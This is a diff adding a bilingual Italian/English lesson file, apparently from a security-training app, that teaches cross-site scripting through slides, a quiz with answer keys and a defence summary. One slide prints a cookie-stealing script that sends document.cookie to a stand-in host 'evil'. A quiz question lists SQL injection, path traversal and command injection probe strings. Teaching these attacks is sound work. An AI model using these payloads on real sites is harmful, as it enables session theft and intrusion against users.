@@ -1,0 +1,154 @@
+id: xss
+kind: learn
+area: web
+level: facile
+order: 4
+minutes: 4
+title: {it: "XSS: codice nel browser altrui", en: "XSS: code in someone else's browser"}
+summary:
+  it: "Come un input non filtrato diventa JavaScript nel browser della vittima, i tre tipi e la difesa giusta."
+  en: "How an unfiltered input becomes JavaScript in the victim's browser, the three types, and the right defence."
+
+slides:
+  - type: concept
+    title: {it: "Cross-site scripting", en: "Cross-site scripting"}
+    text:
+      it: "Inietti del JavaScript che il sito mostra ad altri utenti: il loro browser lo esegue come se fosse del sito."
+      en: "You inject JavaScript that the site shows to other users: their browser runs it as if it came from the site."
+
+  - type: diagram
+    title: {it: "Come arriva alla vittima", en: "How it reaches the victim"}
+    diagram:
+      style: flow
+      steps:
+        - label: {it: "Il tuo input", en: "Your input"}
+          note: {it: "un commento, un nome, un parametro", en: "a comment, a name, a parameter"}
+        - label: {it: "Rimesso nella pagina senza escaping", en: "Put back in the page unescaped"}
+          note: {it: "trattato come HTML, non come testo", en: "treated as HTML, not text"}
+          tone: bad
+        - label: {it: "Il browser della vittima lo esegue", en: "The victim's browser runs it"}
+          note: {it: "con la sua sessione", en: "with their session"}
+          tone: bad
+
+  - type: diagram
+    title: {it: "La differenza", en: "The difference"}
+    diagram:
+      style: compare
+      left:
+        label: {it: "Con escaping", en: "Escaped"}
+        tone: ok
+        code: |
+          &lt;script&gt;...
+        text: {it: "Mostrato come testo, non eseguito.", en: "Shown as text, not run."}
+      right:
+        label: {it: "Senza escaping", en: "Unescaped"}
+        tone: bad
+        code: |
+          <script>...
+        text: {it: "Interpretato come codice ed eseguito.", en: "Interpreted as code and run."}
+
+  - type: concept
+    title: {it: "Tre tipi", en: "Three types"}
+    text:
+      it: "Reflected: nell'URL/richiesta, torna subito. Stored: salvato sul server, colpisce chiunque lo veda. DOM: tutto nel JavaScript del client."
+      en: "Reflected: in the URL/request, bounces straight back. Stored: saved on the server, hits everyone who views it. DOM: entirely in the client's JavaScript."
+
+  - type: code
+    title: {it: "Dalla prova al furto", en: "From probe to theft"}
+    code: |
+      <script>
+      new Image().src='//evil/c?'+document.cookie
+      </script>
+    caption:
+      it: "Una prova innocua è <script>alert(1)</script>; questo invece esfiltra il cookie di sessione."
+      en: "A harmless probe is <script>alert(1)</script>; this one exfiltrates the session cookie."
+
+  - type: concept
+    title: {it: "La difesa", en: "The defence"}
+    text:
+      it: "Codifica l'output in base al contesto (HTML, attributo, JS), aggiungi una Content-Security-Policy e metti HttpOnly sui cookie."
+      en: "Encode output per context (HTML, attribute, JS), add a Content-Security-Policy, and set HttpOnly on cookies."
+
+  - type: recall
+    title: {it: "Ripeti a mente", en: "Recall"}
+    prompt: {it: "Quale attributo del cookie impedisce a document.cookie di leggerlo?", en: "Which cookie attribute stops document.cookie from reading it?"}
+    answer: {it: "`HttpOnly`: il cookie non è più visibile al JavaScript.", en: "`HttpOnly`: the cookie is no longer visible to JavaScript."}
+
+quiz:
+  - id: class
+    kind: identify
+    prompt: {it: "Del codice che gira nel browser di un altro utente del sito: che vulnerabilità è?", en: "Code that runs in another site user's browser: which vulnerability is it?"}
+    options:
+      - {it: "Cross-site scripting (XSS)", en: "Cross-site scripting (XSS)"}
+      - {it: "SQL injection", en: "SQL injection"}
+      - {it: "Path traversal", en: "Path traversal"}
+      - {it: "Buffer overflow", en: "Buffer overflow"}
+      - {it: "Brute force", en: "Brute force"}
+    correct: 0
+    why: {it: "Far eseguire JavaScript nel browser di un altro utente è la definizione di XSS.", en: "Getting JavaScript to run in another user's browser is the definition of XSS."}
+
+  - id: stored
+    kind: identify
+    prompt: {it: "Il payload viene salvato sul server e colpisce chiunque apra la pagina. Che tipo di XSS è?", en: "The payload is saved on the server and hits anyone who opens the page. Which XSS type?"}
+    options:
+      - {it: "Reflected", en: "Reflected"}
+      - {it: "Stored", en: "Stored"}
+      - {it: "DOM", en: "DOM"}
+      - {it: "Blind SQLi", en: "Blind SQLi"}
+      - {it: "CSRF", en: "CSRF"}
+    correct: 1
+    why: {it: "Se è memorizzato lato server e servito ad altri, è Stored XSS (il più pericoloso: colpisce tutti).", en: "If it's stored server-side and served to others, it's Stored XSS (the most dangerous: it hits everyone)."}
+
+  - id: defense
+    kind: approach
+    prompt: {it: "Qual è la difesa generale più efficace contro l'XSS?", en: "What is the most effective general defence against XSS?"}
+    options:
+      - {it: "Disattivare JavaScript nel sito", en: "Turning off JavaScript on the site"}
+      - {it: "Nascondere i messaggi d'errore", en: "Hiding error messages"}
+      - {it: "Usare password più lunghe", en: "Using longer passwords"}
+      - {it: "Codificare l'output in base al contesto", en: "Encoding output per context"}
+      - {it: "Vietare la lettera < lato client", en: "Banning the < character on the client"}
+    correct: 3
+    why: {it: "Codificare l'output nel contesto giusto fa sì che l'input resti testo e non diventi codice. Un filtro lato client si aggira; la CSP e HttpOnly sono difese in più.", en: "Encoding output in the right context keeps the input as text instead of code. A client-side filter is bypassable; CSP and HttpOnly are extra layers."}
+
+  - id: cookie
+    kind: identify
+    prompt: {it: "Quale flag del cookie impedisce il furto via document.cookie?", en: "Which cookie flag prevents theft via document.cookie?"}
+    options:
+      - {it: "Secure", en: "Secure"}
+      - {it: "SameSite", en: "SameSite"}
+      - {it: "Path", en: "Path"}
+      - {it: "Max-Age", en: "Max-Age"}
+      - {it: "HttpOnly", en: "HttpOnly"}
+    correct: 4
+    why: {it: "HttpOnly nasconde il cookie al JavaScript. Secure lo limita a HTTPS, SameSite aiuta contro il CSRF: utili ma per altro.", en: "HttpOnly hides the cookie from JavaScript. Secure limits it to HTTPS, SameSite helps against CSRF: useful but for other things."}
+
+  - id: probe
+    kind: command
+    prompt: {it: "Quale prova minima conferma un XSS riflesso in un campo?", en: "Which minimal probe confirms a reflected XSS in a field?"}
+    options:
+      - {it: "' OR '1'='1", en: "' OR '1'='1"}
+      - {it: "../../etc/passwd", en: "../../etc/passwd"}
+      - {it: "<script>alert(1)</script>", en: "<script>alert(1)</script>"}
+      - {it: "; sleep 5", en: "; sleep 5"}
+      - {it: "admin'-- -", en: "admin'-- -"}
+    correct: 2
+    why: {it: "Se `<script>alert(1)</script>` fa comparire il popup, il tuo HTML viene eseguito: XSS. Gli altri payload testano SQLi, traversal o command injection.", en: "If `<script>alert(1)</script>` pops the box, your HTML is executed: XSS. The others test SQLi, traversal or command injection."}
+
+concepts:
+  - id: web.xss.what
+    name: {it: "Cos'e l'XSS", en: "What XSS is"}
+    desc: {it: "Codice (di solito JavaScript) iniettato in una pagina che viene eseguito nel browser di un'altra vittima.", en: "Code (usually JavaScript) injected into a page and run in another victim's browser."}
+    links: [web.xss.cause, web.xss.types, web.xss.defense]
+  - id: web.xss.cause
+    name: {it: "Output senza escaping", en: "Output without escaping"}
+    desc: {it: "La causa: l'input viene rimesso nella pagina senza escaping, cosi il browser lo tratta come codice.", en: "The cause: input is placed back in the page without escaping, so the browser treats it as code."}
+    links: [web.xss.defense]
+  - id: web.xss.types
+    name: {it: "Riflessa, stored, DOM", en: "Reflected, stored, DOM"}
+    desc: {it: "Tre tipi: riflessa (nell'URL), stored (salvata sul server), DOM (nel JavaScript lato client).", en: "Three kinds: reflected (in the URL), stored (saved on the server), DOM (in client-side JavaScript)."}
+    links: []
+  - id: web.xss.defense
+    name: {it: "Difesa: escaping e CSP", en: "Defense: escaping and CSP"}
+    desc: {it: "Fare escaping dell'output nel contesto giusto e limitare cosa puo girare con una Content-Security-Policy.", en: "Escape output in the right context and limit what can run with a Content-Security-Policy."}
+    links: []
